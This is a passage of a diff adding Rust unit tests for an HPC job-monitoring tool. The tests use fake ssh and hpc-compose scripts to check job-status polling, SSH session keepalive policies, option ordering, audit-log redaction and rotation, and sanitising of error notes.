+            ("haicore", "login.haicore.example")
+        );
+        assert_eq!(
+            sign_in.summary,
+            "sign-in needed · 1 job not updating · Slurm mail still active"
+        );
+        assert_eq!(sign_in.affected_jobs, 1, "only the running job is stuck");
+        assert_eq!(
+            expired.snapshot.session_transitions,
+            vec![sign_in.clone()],
+            "the sign-in alert supersedes the earlier reconnect"
+        );
+        assert_eq!(expired.snapshot.jobs.len(), 2, "jobs are carried forward");
+        assert_eq!(read_snapshot(&state_dir).unwrap(), expired.snapshot);
+    }
+
+    #[test]
+    fn poll_detects_new_failure_after_baseline_and_carries_it_forward() {
+        use std::os::unix::fs::PermissionsExt;
+
+        let tmp = tempfile::tempdir().unwrap();
+        let project_root = tmp.path().join("project");
+        let state_dir = tmp.path().join("state");
+        fs::create_dir_all(&project_root).unwrap();
+        let fake_bin = tmp.path().join("hpc-compose");
+        fs::write(&fake_bin, "#!/bin/sh\ncat payload.json\n").unwrap();
+        fs::set_permissions(&fake_bin, fs::Permissions::from_mode(0o755)).unwrap();
+        let config = BarConfig {
+            hpc_compose_bin: fake_bin.display().to_string(),
+            ..BarConfig::default()
+        };
+        let registry = ProjectsRegistry {
+            projects: vec![local_project(&project_root)],
+        };
+        let write_payload = |level: &str, state: &str, terminal: bool| {
+            let payload = serde_json::json!({
+                "schema_version": 1,
+                "jobs": [{
+                    "job_id": "501",
+                    "scheduler_state": state,
+                    "scheduler_terminal": terminal,
+                    "attention": { "level": level, "headline": format!("job {level}") },
+                    "freshness": { "state": "live" }
+                }]
+            });
+            fs::write(project_root.join("payload.json"), payload.to_string()).unwrap();
+        };
+
+        write_payload("running", "RUNNING", false);
+        let first = poll_all_projects(&config, &registry, &state_dir, false).unwrap();
+        assert!(first.new_transitions.is_empty(), "first poll is a baseline");
+
+        write_payload("failed", "FAILED", true);
+        let second = poll_all_projects(&config, &registry, &state_dir, false).unwrap();
+        assert_eq!(second.new_transitions.len(), 1);
+        assert_eq!(
+            second.new_transitions[0].kind,
+            crate::snapshot::TransitionKind::Failed
+        );
+
+        let third = poll_all_projects(&config, &registry, &state_dir, false).unwrap();
+        assert!(third.new_transitions.is_empty(), "no repeat alert");
+        assert_eq!(
+            third.snapshot.transitions.len(),
+            1,
+            "carried for late readers"
+        );
+        assert_eq!(read_snapshot(&state_dir).unwrap(), third.snapshot);
+    }
+
+    #[test]
+    fn paused_cluster_without_running_jobs_does_not_delay_a_fleet_whose_running_job_is_local() {
+        use std::os::unix::fs::PermissionsExt;
+
+        let tmp = tempfile::tempdir().unwrap();
+        let state_dir = tmp.path().join("state");
+        // The SSH master is alive; the cluster is paused by the keepalive
+        // policy alone.
+        let fake_ssh = tmp.path().join("ssh");
+        fs::write(&fake_ssh, "#!/bin/sh\nexit 0\n").unwrap();
+        let fake_bin = tmp.path().join("hpc-compose");
+        fs::write(&fake_bin, "#!/bin/sh\ncat payload.json\n").unwrap();
+        for script in [&fake_ssh, &fake_bin] {
+            fs::set_permissions(script, fs::Permissions::from_mode(0o755)).unwrap();
+        }
+        let config = BarConfig {
+            hpc_compose_bin: fake_bin.display().to_string(),
+            ssh_bin: fake_ssh.display().to_string(),
+            keepalive_policy: KeepalivePolicy::Manual,
+            ..BarConfig::default()
+        };
+        // Two projects of one profile: one runs on this machine, the other
+        // on the cluster.
+        let project = |alias: &str, remote: Option<&str>, job: serde_json::Value| {
+            let root = tmp.path().join(alias);
+            fs::create_dir_all(&root).unwrap();
+            let payload = serde_json::json!({ "schema_version": 1, "jobs": [job] });
+            fs::write(root.join("payload.json"), payload.to_string()).unwrap();
+            TrackedProject {
+                alias: alias.to_string(),
+                project_root: root,
+                compose_file: None,
+                profile: Some("haicore".to_string()),
+                remote: remote.map(str::to_string),
+                notify_email_configured: false,
+            }
+        };
+        let registry = ProjectsRegistry {
+            projects: vec![
+                project(
+                    "notebook",
+                    None,
+                    serde_json::json!({
+                        "job_id": "701", "scheduler_state": "RUNNING",
+                        "scheduler_terminal": false,
+                        "attention": { "level": "running", "headline": "training" }
+                    }),
+                ),
+                project(
+                    "evaluator",
+                    Some("login.haicore.example"),
+                    serde_json::json!({
+                        "job_id": "702", "scheduler_state": "COMPLETED",
+                        "scheduler_terminal": true,
+                        "attention": { "level": "completed", "headline": "done" }
+                    }),
+                ),
+            ],
+        };
+
+        // A manual poll reaches the cluster and learns its finished job.
+        let manual = poll_all_projects(&config, &registry, &state_dir, true).unwrap();
+        assert_eq!(manual.snapshot.jobs.len(), 2);
+        assert_eq!(manual.snapshot.fleet_freshness, Freshness::Live);
+
+        // The automatic poll leaves the cluster alone. Its only job is
+        // finished, and the one running job is local and observed live, so
+        // the fleet is live although the cluster's session is paused.
+        let automatic = poll_all_projects(&config, &registry, &state_dir, false).unwrap();
+        assert_eq!(automatic.snapshot.sessions.len(), 1);
+        assert_eq!(automatic.snapshot.sessions[0].freshness, Freshness::Stale);
+        let running: Vec<&JobCardSnapshot> = automatic
+            .snapshot
+            .jobs
+            .iter()
+            .filter(|job| !job.terminal)
+            .collect();
+        assert_eq!(running.len(), 1);
+        assert_eq!(
+            (running[0].job_id.as_str(), running[0].freshness),
+            ("701", Freshness::Live)
+        );
+        assert_eq!(automatic.snapshot.fleet_freshness, Freshness::Live);
+    }
+
+    #[test]
+    fn check_ssh_mux_places_fail_closed_first_splits_quoted_opts_redacts_audit_and_times_out() {
+        use std::os::unix::fs::PermissionsExt;
+
+        let tmp = tempfile::tempdir().unwrap();
+        let state_dir = tmp.path().join("state");
+        let args_log = tmp.path().join("ssh.args");
+        let fake_ssh = tmp.path().join("ssh");
+        fs::write(
+            &fake_ssh,
+            format!(
+                "#!/bin/sh\nfor a in \"$@\"; do printf '%s\\n' \"$a\"; done > '{}'\nexit 0\n",
+                args_log.display()
+            ),
+        )
+        .unwrap();
+        fs::set_permissions(&fake_ssh, fs::Permissions::from_mode(0o755)).unwrap();
+
+        let opts =
+            "-i \"/path with spaces/id_ed25519\" -o 'ProxyCommand=ssh -W %h:%p jump' -p 2222";
+        assert!(check_ssh_mux_local(
+            &fake_ssh.display().to_string(),
+            "u@login.example",
+            Some(opts),
+            &state_dir,
+        ));
+        let recorded: Vec<String> = fs::read_to_string(&args_log)
+            .unwrap()
+            .lines()
+            .map(str::to_string)
+            .collect();
+        // Fail-closed options come BEFORE user options; fallback ControlPath comes AFTER.
+        assert_eq!(
+            &recorded[..4],
+            ["-o", "BatchMode=yes", "-o", "ControlMaster=no"]
+        );
+        assert_eq!(recorded[4], "-i");
+        assert_eq!(recorded[5], "/path with spaces/id_ed25519");
+        assert_eq!(recorded[6], "-o");
+        assert_eq!(recorded[7], "ProxyCommand=ssh -W %h:%p jump");
+        let cp_idx = recorded
+            .iter()
+            .position(|a| a == "ControlPath=~/.ssh/cm-%r@%h:%p")
+            .unwrap();
+        let port_idx = recorded.iter().position(|a| a == "2222").unwrap();
+        assert!(
+            cp_idx > port_idx,
+            "fallback ControlPath must follow user opts: {recorded:?}"
+        );
+
+        // Audit log redacts sensitive SSH options (`-i` and `ProxyCommand`).
+        let audit_raw = fs::read_to_string(state_dir.join("audit.jsonl")).unwrap();
+        assert!(!audit_raw.contains("id_ed25519"), "{audit_raw}");
+        assert!(!audit_raw.contains("ssh -W"), "{audit_raw}");
+        assert!(audit_raw.contains("<redacted>"), "{audit_raw}");
+
+        // Malformed quotes fail closed without spawning ssh.
+        assert!(!check_ssh_mux_local(
+            &fake_ssh.display().to_string(),
+            "u@login.example",
+            Some("-i \"unclosed"),
+            &state_dir,
+        ));
+
+        // Hung ssh is killed and reaped within timeout.
+        let hung_ssh = tmp.path().join("hung-ssh");
+        fs::write(&hung_ssh, "#!/bin/sh\nsleep 30\n").unwrap();
+        fs::set_permissions(&hung_ssh, fs::Permissions::from_mode(0o755)).unwrap();
+        let t0 = Instant::now();
+        assert!(!check_ssh_mux_local_with_timeout(
+            &hung_ssh.display().to_string(),
+            "u@login.example",
+            None,
+            &state_dir,
+            Duration::from_millis(120),
+        ));
+        assert!(t0.elapsed() < Duration::from_secs(5));
+    }
+
+    #[test]
+    fn poll_forwards_remote_equals_and_compose_file_isolates_errors_and_dedups_profileless_sessions()
+     {
+        use std::os::unix::fs::PermissionsExt;
+
+        let tmp = tempfile::tempdir().unwrap();
+        let state_dir = tmp.path().join("state");
+        let fake_ssh = tmp.path().join("ssh");
+        fs::write(&fake_ssh, "#!/bin/sh\nexit 0\n").unwrap();
+        let args_log = tmp.path().join("compose.args");
+        let fake_bin = tmp.path().join("hpc-compose");
+        fs::write(
+            &fake_bin,
+            format!(
+                "#!/bin/sh\nfor a in \"$@\"; do printf '%s\\n' \"$a\"; done >> '{}'\nif [ -f fail ]; then echo 'boom\x1b[31m' >&2; exit 2; fi\ncat payload.json\n",
+                args_log.display()
+            ),
+        )
+        .unwrap();
+        for script in [&fake_ssh, &fake_bin] {
+            fs::set_permissions(script, fs::Permissions::from_mode(0o755)).unwrap();
+        }
+        let mk_proj = |alias: &str, fail: bool, compose_file: Option<&str>, job_id: &str| {
+            let root = tmp.path().join(alias);
+            fs::create_dir_all(&root).unwrap();
+            if fail {
+                fs::write(root.join("fail"), "1").unwrap();
+            }
+            let payload = serde_json::json!({
+                "schema_version": 1,
+                "jobs": [{
+                    "job_id": job_id,
+                    "scheduler_state": "RUNNING",
+                    "scheduler_terminal": false,
+                    "attention": { "level": "ok", "headline": "ok" },
+                    "freshness": { "state": "live" }
+                }]
+            });
+            fs::write(root.join("payload.json"), payload.to_string()).unwrap();
+            TrackedProject {
+                alias: alias.to_string(),
+                project_root: root,
+                compose_file: compose_file.map(str::to_string),
+                profile: None,
+                remote: Some("u@shared.example".to_string()),
+                notify_email_configured: false,
+            }
+        };
+        let registry = ProjectsRegistry {
+            projects: vec![
+                mk_proj("broken", true, Some("broken.yaml"), "101"),
+                mk_proj("alpha", false, Some("custom.yaml"), "102"),
+                mk_proj("beta", false, None, "103"),
+            ],
+        };
+        let config = BarConfig {
+            hpc_compose_bin: fake_bin.display().to_string(),
+            ssh_bin: fake_ssh.display().to_string(),
+            ..BarConfig::default()
+        };
+
+        let res = poll_all_projects(&config, &registry, &state_dir, false).unwrap();
+        // Error in `broken` did NOT stop `alpha` and `beta` from succeeding.
+        let ids: Vec<&str> = res
+            .snapshot
+            .jobs
+            .iter()
+            .map(|j| j.job_id.as_str())
+            .collect();
+        assert_eq!(ids, vec!["102", "103"]);
+        // All three profile-less projects share one login_host -> ONE deduplicated session row.
+        assert_eq!(res.snapshot.sessions.len(), 1);
+        assert_eq!(res.snapshot.sessions[0].settings_profile, None);
+        assert_eq!(res.snapshot.sessions[0].login_host, "u@shared.example");
+        assert_eq!(res.snapshot.sessions[0].freshness, Freshness::Offline);
+        let note = res.snapshot.sessions[0].note.as_deref().unwrap();
+        assert!(!note.contains('\x1b'), "error note sanitized: {note:?}");
+
+        // `--remote=<host>` passed as ONE arg and `-f custom.yaml` forwarded.
+        let argv: Vec<String> = fs::read_to_string(&args_log)
+            .unwrap()
+            .lines()
+            .map(str::to_string)
+            .collect();
+        assert!(
+            argv.contains(&"--remote=u@shared.example".to_string()),
+            "{argv:?}"
+        );
+        assert!(
+            !argv.contains(&"--remote".to_string()),
+            "must not split --remote: {argv:?}"
+        );
+        assert!(
+            argv.windows(2).any(|w| w == ["-f", "custom.yaml"]),
+            "{argv:?}"
+        );
+    }
+
+    #[test]
+    fn while_jobs_active_pauses_when_idle_and_cap_hours_resets_after_mux_expiry() {
+        use std::os::unix::fs::PermissionsExt;
+
+        let tmp = tempfile::tempdir().unwrap();
+        let state_dir = tmp.path().join("state");
+        let ssh_exit = tmp.path().join("ssh-exit");
+        let fake_ssh = tmp.path().join("ssh");
+        fs::write(
+            &fake_ssh,
+            format!("#!/bin/sh\nexit \"$(cat '{}')\"\n", ssh_exit.display()),
+        )
+        .unwrap();
+        let compose_calls = tmp.path().join("compose-calls.log");
+        let fake_bin = tmp.path().join("hpc-compose");
+        fs::write(
+            &fake_bin,
+            format!(
+                "#!/bin/sh\necho call >> '{}'\ncat payload.json\n",
+                compose_calls.display()
+            ),
+        )
+        .unwrap();
+        for script in [&fake_ssh, &fake_bin] {
+            fs::set_permissions(script, fs::Permissions::from_mode(0o755)).unwrap();
+        }
+        let root = tmp.path().join("proj");
+        fs::create_dir_all(&root).unwrap();
+        let payload = serde_json::json!({
+            "schema_version": 1,
+            "jobs": [{
+                "job_id": "801",
+                "scheduler_state": "COMPLETED",
+                "scheduler_terminal": true,
+                "attention": { "level": "completed", "headline": "done" },
+                "freshness": { "state": "live" }
+            }]
+        });
+        fs::write(root.join("payload.json"), payload.to_string()).unwrap();
+        let registry = ProjectsRegistry {
+            projects: vec![TrackedProject {
+                alias: "proj".to_string(),
+                project_root: root,
+                compose_file: None,
+                profile: Some("haicore".to_string()),
+                remote: Some("u@haicore.example".to_string()),
+                notify_email_configured: false,
+            }],
+        };
+        let config = BarConfig {
+            hpc_compose_bin: fake_bin.display().to_string(),
+            ssh_bin: fake_ssh.display().to_string(),
+            keepalive_policy: KeepalivePolicy::WhileJobsActive,
+            ..BarConfig::default()
+        };
+
+        // Poll 1: project not yet baselined -> runs once to establish baseline.
+        fs::write(&ssh_exit, "0").unwrap();
+        let first = poll_all_projects(&config, &registry, &state_dir, false).unwrap();
+        assert_eq!(first.snapshot.sessions[0].freshness, Freshness::Live);
+        assert_eq!(
+            fs::read_to_string(&compose_calls).unwrap().lines().count(),
+            1
+        );
+
+        // Poll 2: project is now baselined with ONLY terminal jobs -> paused!
+        let second = poll_all_projects(&config, &registry, &state_dir, false).unwrap();
+        assert_eq!(second.snapshot.sessions[0].freshness, Freshness::Stale);
+        assert_eq!(
+            fs::read_to_string(&compose_calls).unwrap().lines().count(),
+            1,
+            "WhileJobsActive must not renew ControlPersist when idle"
+        );
+
+        // CapHours: seed an old session_opened_seen_unix (10h ago), expire mux,
+        // and verify `!mux_live` clears it so signing back in gets a fresh cap.
+        let cap_config = BarConfig {
+            keepalive_policy: KeepalivePolicy::CapHours { cap_hours: 2 },
+            ..config
+        };
+        let mut seen = load_seen_state(&state_dir);
+        seen.session_opened_seen_unix
+            .insert("haicore".to_string(), 1_000);
+        save_seen_state(&state_dir, &seen).unwrap();
+        fs::write(&ssh_exit, "255").unwrap();
+        let expired = poll_all_projects(&cap_config, &registry, &state_dir, false).unwrap();
+        assert_eq!(
+            expired.snapshot.sessions[0].freshness,
+            Freshness::AuthRequired
+        );
+        assert!(
+            !load_seen_state(&state_dir)
+                .session_opened_seen_unix
+                .contains_key("haicore"),
+            "!mux_live must clear session_opened_seen_unix"
+        );
+
+        // User signs back in -> fresh CapHours window allows polling immediately!
+        fs::write(&ssh_exit, "0").unwrap();
+        let resigned = poll_all_projects(&cap_config, &registry, &state_dir, false).unwrap();
+        assert_eq!(resigned.snapshot.sessions[0].freshness, Freshness::Live);
+        assert_eq!(
+            fs::read_to_string(&compose_calls).unwrap().lines().count(),
+            2
+        );
+    }
+
+    #[test]
+    fn audit_log_rotates_above_limit_with_owner_only_permissions() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state_dir = tmp.path().join("state");
+        ensure_private_dir(&state_dir).unwrap();
+        let path = state_dir.join("audit.jsonl");
+        let mut seed = String::new();
+        for i in 0..AUDIT_MAX_ENTRIES + 50 {
+            let line = serde_json::to_string(&AuditLogEntry {
+                ts_unix: i as u64,
+                program: "ssh".to_string(),
+                argv: vec!["-O".to_string(), "check".to_string()],
+                exit_code: Some(0),
+                duration_ms: 1,
+                note: Some("mux_live".to_string()),
+            })
+            .unwrap();
+            seed.push_str(&line);
+            seed.push('\n');
+        }
+        fs::write(&path, seed).unwrap();
+
+        append_audit_entry(
+            &state_dir,
+            &AuditLogEntry {
+                ts_unix: 99_999,
+                program: "ssh".to_string(),
+                argv: vec!["-O".to_string(), "check".to_string()],
+                exit_code: Some(0),
+                duration_ms: 1,
+                note: Some("newest".to_string()),
+            },
+        );
+        let raw = fs::read_to_string(&path).unwrap();
+        let lines: Vec<&str> = raw.lines().collect();
+        assert_eq!(lines.len(), AUDIT_KEEP_ENTRIES);
+        assert!(lines.last().unwrap().contains("99999"));
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            let mode = fs::metadata(&path).unwrap().permissions().mode() & 0o777;
+            assert_eq!(mode, 0o600);
+        }
+    }
+}
